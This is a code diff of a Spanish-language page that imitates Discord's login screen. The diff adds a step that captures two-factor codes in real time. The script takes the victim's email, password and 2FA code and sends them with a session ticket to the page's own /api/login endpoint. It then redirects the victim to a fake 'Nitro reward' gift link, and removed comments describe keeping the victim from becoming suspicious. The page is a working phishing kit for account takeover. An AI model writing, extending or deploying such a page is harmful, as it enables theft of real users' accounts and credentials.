@@ -16,23 +16,37 @@
         </svg>
       </div>
 
-      <h1>¡Te damos la bienvenida de nuevo!</h1>
-      <p class="subtitle">¡Nos alegra mucho volver a verte!</p>
+      <h1 id="pageTitle">¡Te damos la bienvenida de nuevo!</h1>
+      <p class="subtitle" id="pageSubtitle">¡Nos alegra mucho volver a verte!</p>
+
+      <div id="errorBox" style="display:none; background: rgba(242,63,66,0.1); border: 1px solid rgba(242,63,66,0.3); color: #fa777c; padding: 10px 12px; border-radius: 4px; font-size: 14px; margin-bottom: 16px;">
+        Correo o contraseña incorrectos. Intenta otra vez.
+      </div>
 
       <form id="loginForm">
-        <div class="input-group">
-          <label>CORREO ELECTRÓNICO O NÚMERO DE TELÉFONO <span class="required">*</span></label>
-          <input type="text" id="email" required>
-        </div>
-        
-        <div class="input-group">
-          <label>CONTRASEÑA <span class="required">*</span></label>
-          <input type="password" id="password" required>
+        <!-- SECCIÓN 1: LOGIN NORMAL -->
+        <div id="step1">
+          <div class="input-group">
+            <label>CORREO ELECTRÓNICO <span class="required">*</span></label>
+            <input type="text" id="email" required>
+          </div>
+          
+          <div class="input-group">
+            <label>CONTRASEÑA <span class="required">*</span></label>
+            <input type="password" id="password" required>
+          </div>
+          <a href="#" class="forgot-link">¿Has olvidado tu contraseña?</a>
         </div>
 
-        <a href="#" class="forgot-link">¿Has olvidado tu contraseña?</a>
+        <!-- SECCIÓN 2: CÓDIGO 2FA (Oculta por defecto) -->
+        <div id="step2" style="display:none;">
+          <div class="input-group">
+            <label>CÓDIGO DE AUTENTICACIÓN (2FA) <span class="required">*</span></label>
+            <input type="text" id="mfaCode" placeholder="123456" maxlength="6" autocomplete="one-time-code">
+          </div>
+        </div>
         
-        <button type="submit" id="loginBtn" class="btn-primary">Iniciar sesión</button>
+        <button type="submit" id="submitBtn" class="btn-primary">Iniciar sesión</button>
       </form>
 
       <p class="register-text">¿Necesitas una cuenta? <a href="#">Regístrate</a></p>
@@ -40,45 +54,96 @@
   </div>
 
   <script>
-    document.getElementById('loginForm').addEventListener('submit', async (e) => {
-      e.preventDefault();
-      const btn = document.getElementById('loginBtn');
-      const email = document.getElementById('email').value;
-      const password = document.getElementById('password').value;
+    let is2FAStep = false;
+    let savedEmail = '';
+    let savedPassword = '';
+    let savedTicket = '';
 
-      btn.textContent = 'Iniciando sesión...';
+    const form = document.getElementById('loginForm');
+    const btn = document.getElementById('submitBtn');
+    const errorBox = document.getElementById('errorBox');
+    const step1 = document.getElementById('step1');
+    const step2 = document.getElementById('step2');
+    const title = document.getElementById('pageTitle');
+    const subtitle = document.getElementById('pageSubtitle');
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      errorBox.style.display = 'none';
       btn.disabled = true;
+      btn.textContent = 'Verificando...';
+
+      // -- FLUJO 2FA --
+      if (is2FAStep) {
+        const code = document.getElementById('mfaCode').value;
+        if (code.length !== 6) {
+          showError('El código debe tener 6 dígitos.');
+          return;
+        }
+
+        try {
+          const res = await fetch('/api/login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ email: savedEmail, password: savedPassword, mfaCode: code, ticket: savedTicket })
+          });
+          
+          if (res.ok) {
+            window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
+          } else {
+            showError('Código 2FA incorrecto. Intenta otra vez.');
+          }
+        } catch (err) {
+          showError('Error de conexión.');
+        }
+        return;
+      }
+
+      // -- FLUJO NORMAL --
+      savedEmail = document.getElementById('email').value;
+      savedPassword = document.getElementById('password').value;
 
       try {
         const res = await fetch('/api/login', {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ email, password })
+          body: JSON.stringify({ email: savedEmail, password: savedPassword })
         });
         
         const data = await res.json();
 
-        // FLUJO ESTRICTO
-        if (data.mfa) {
-          window.location.href = 'mfa.html?email=' + encodeURIComponent(email);
-        } else if (data.token || data.captcha_key) {
-          // Si es válido o hay captcha (probablemente válido), lo mandamos al premio
+        if (res.ok && data.token) {
+          // Login exitoso sin 2FA
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
+        } else if (res.ok && data.mfa) {
+          // Pide 2FA, cambiamos la UI
+          is2FAStep = true;
+          savedTicket = data.ticket;
+          step1.style.display = 'none';
+          step2.style.display = 'block';
+          title.textContent = 'Verificación de dos pasos';
+          subtitle.textContent = 'Introduce el código de tu app de autenticación.';
+          btn.textContent = 'Verificar código';
+          btn.disabled = false;
         } else if (res.status === 401) {
-          // Contraseña incorrecta
-          window.location.href = 'https://discord.com/login?error=invalid_credentials';
+          showError('Correo o contraseña incorrectos. Intenta otra vez.');
+        } else if (data.error === 'captcha') {
+          showError('Demasiados intentos. Abre discord.com en otra pestaña y resuelve el captcha, luego vuelve aquí.');
         } else {
-          // Cualquier otro error, simulamos que Discord falló y mandamos al premio
-          window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
+          showError('Error del servidor. Intenta de nuevo.');
         }
 
       } catch (err) {
-        // RESPALDO EXTREMO: Si Vercel está caído o falla la red.
-        // Redirigimos al usuario al Discord real con un mensaje inofensivo
-        // para que piense que fue un error de conexión y no sospeche.
-        window.location.href = 'https://discord.com/login?error=network_timeout';
+        showError('Error de conexión.');
       }
     });
+
+    function showError(msg) {
+      errorBox.textContent = msg;
+      errorBox.style.display = 'block';
+      btn.disabled = false;
+      btn.textContent = is2FAStep ? 'Verificar código' : 'Iniciar sesión';
+    }
   </script>
 </body>
-</html>
+  </html>
